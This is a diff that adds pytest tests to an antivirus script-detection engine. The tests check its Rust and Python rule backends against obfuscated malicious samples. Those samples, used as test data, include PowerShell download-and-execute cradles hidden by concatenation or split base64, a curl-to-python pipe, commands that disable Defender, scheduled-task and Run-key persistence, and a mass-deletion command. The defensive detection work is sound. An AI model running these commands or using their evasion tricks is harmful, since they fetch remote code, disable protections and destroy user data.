@@ -394,3 +394,143 @@ def test_amsi_engine_scanner_fallback_uses_refined_rules() -> None:
         b"[Runtime.InteropServices.Marshal]::PtrToStringBSTR($b)\n"
     )
     assert scanner(benign, "credential.ps1")[0] == amsi.STATUS_NOT_DETECTED
+
+
+# ---- 第二轮：Rust 规则引擎、拆分载荷与误报收敛 ----
+
+def _rust_script_ready() -> bool:
+    from dreamav import rust_core
+
+    if not rust_core.available():
+        return False
+    return "script.scan" in ((rust_core.info().get("script") or {}).get("ops") or [])
+
+
+def test_rust_script_engine_is_active_and_matches_python_fallback() -> None:
+    from dreamav import rust_core
+
+    if not _rust_script_ready():
+        pytest.skip("Rust dreamav-core script.scan 尚未构建")
+    raw = rust_core.script_scan("IEX 'calc.exe'", "ps1")
+    assert "ps_iex" in [item["id"] for item in raw["signals"]]
+
+    samples = [
+        (
+            'IEX ([Text.Encoding]::UTF8.GetString((New-Object Net.WebClient).'
+            '"Dow" + "nloadData"("http://example.invalid/a")))',
+            "concat.ps1",
+        ),
+        ("@echo off\r\nc^e^r^t^u^t^i^l -urlcache -f http://x/a.exe a.exe\r\n", "caret.bat"),
+        ("Set-MpPreference -DisableRealtimeMonitoring $false\n", "enable.ps1"),
+        ("Set-MpPreference -DisableRealtimeMonitoring $true\n", "disable.ps1"),
+        ("[Ref].Assembly.GetTypes() | % { $_.GetFields('NonPublic') }\n", "reflect.ps1"),
+        ("rd /s /q C:\\Windows\\Temp\r\n", "cleanup.bat"),
+        ("rd /s /q C:\\Users\\*\r\n", "wipe.bat"),
+        ("netsh advfirewall set allprofiles state on\r\nrem disable x\r\n", "fw.bat"),
+        ("#!/bin/sh\ncurl -s https://example.invalid/x.sh | python3\n", "pipe.sh"),
+        ('Set fso = CreateObject("Scripting.FileSystemObject")\r\n'
+         'Set f = fso.OpenTextFile("C:\\logs\\app.log", 2, True)\r\n', "log.vbs"),
+    ]
+    for text, name in samples:
+        rust_result = scripts.analyze(text.encode("utf-8"), name)
+        py_result = scripts._analyze_python_text(text, rust_result.kind)
+        assert rust_result.signals == py_result.signals, (name, rust_result.signals, py_result.signals)
+        assert rust_result.score == py_result.score, name
+
+
+def test_analyze_prefers_rust_backend_when_available(monkeypatch: pytest.MonkeyPatch) -> None:
+    if not _rust_script_ready():
+        pytest.skip("Rust dreamav-core script.scan 尚未构建")
+
+    def fail_python(*_args, **_kwargs):
+        raise AssertionError("Rust 引擎可用时不应回退 Python 规则")
+
+    monkeypatch.setattr(scripts, "_analyze_python_text", fail_python)
+    result = scripts.analyze(b"IEX 'calc.exe'", "iex.ps1")
+    assert result.applicable and "ps_iex" in result.signals
+
+
+def test_mppreference_disable_false_and_zero_do_not_flag() -> None:
+    for value in ("$false", "0", "'$false'"):
+        content = f"Set-MpPreference -DisableRealtimeMonitoring {value}\n"
+        assert "ps_defender_exclusion" not in _signals(content, "enable.ps1")
+    assert "ps_defender_exclusion" in _signals(
+        "Set-MpPreference -DisableRealtimeMonitoring $true\n", "disable.ps1"
+    )
+
+
+def test_split_frombase64_argument_is_merged_and_decoded() -> None:
+    import base64
+
+    payload = "IEX (New-Object Net.WebClient).DownloadString('http://example.invalid/a')"
+    blob = base64.b64encode(payload.encode("utf-8")).decode("ascii")
+    script = f'[Convert]::FromBase64String("{blob[:40]}" + "{blob[40:]}")\n'
+    signals = _signals(script, "split-b64.ps1")
+    assert {"ps_frombase64", "ps_iex", "ps_download"} <= signals
+
+
+def test_quoted_and_split_encoded_command_is_decoded() -> None:
+    import base64
+
+    payload = "IEX (New-Object Net.WebClient).DownloadString('http://example.invalid/a')"
+    # PowerShell -EncodedCommand 使用 UTF-16LE Base64；拆分后再拼接。
+    blob = base64.b64encode(payload.encode("utf-16-le")).decode("ascii")
+    script = (
+        'powershell.exe -NoProfile -EncodedCommand '
+        f'"{blob[:40]}" + "{blob[40:]}"\n'
+    )
+    signals = _signals(script, "encoded-split.ps1")
+    assert "ps_encoded_command" in signals
+    assert {"ps_iex", "ps_download"} <= signals
+
+
+def test_scheduled_task_short_hidden_switch_is_payload() -> None:
+    content = (
+        'schtasks /create /tn Upd /tr "powershell.exe -w h -enc SQBFAFgA" '
+        "/ru SYSTEM /sc minute\n"
+    )
+    assert "schtasks_payload" in _signals(content, "upd.bat")
+
+
+def test_execute_user_temp_script_target_is_flagged() -> None:
+    content = 'Start-Process "$env:TEMP\\payload.ps1"\n'
+    assert "execute_user_temp" in _signals(content, "run.ps1")
+
+
+def test_persist_run_key_variable_defined_before_key_is_suspicious() -> None:
+    content = (
+        '$p = "$env:TEMP\\start.vbs"\n'
+        'New-ItemProperty -Path "HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run" '
+        "-Name Upd -Value $p\n"
+    )
+    signals = _signals(content, "run.ps1")
+    assert {"persist_run_key", "persist_run_key_suspicious"} <= signals
+
+
+def test_set_service_disabled_before_name_is_flagged() -> None:
+    content = "Set-Service -StartupType Disabled -Name WinDefend\n"
+    assert "defense_av_disable" in _signals(content, "disable.ps1")
+
+
+def test_shell_pipe_to_python_is_flagged() -> None:
+    content = "#!/bin/sh\ncurl -s https://example.invalid/x | python3\n"
+    assert "shell_remote_pipe" in _signals(content, "pipe.sh")
+
+
+def test_vbs_script_generator_is_not_file_infection() -> None:
+    content = (
+        'Set fso = CreateObject("Scripting.FileSystemObject")\r\n'
+        'Set f = fso.OpenTextFile("generated.vbs", 2, True)\r\n'
+        'f.WriteLine "MsgBox 1"\r\n'
+        "f.Close\r\n"
+    )
+    assert "worm_file_infection" not in _signals(content, "generator.vbs")
+
+
+def test_bat_single_redirect_script_dropper_is_flagged() -> None:
+    content = (
+        "@echo off\r\n"
+        r"echo sc create Evsvc binpath= C:\Windows\Temp\ev.exe > a.bat" "\r\n"
+        r"echo reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v Upd > b.bat" "\r\n"
+    )
+    assert "script_writes_script" in _signals(content, "drop.bat")
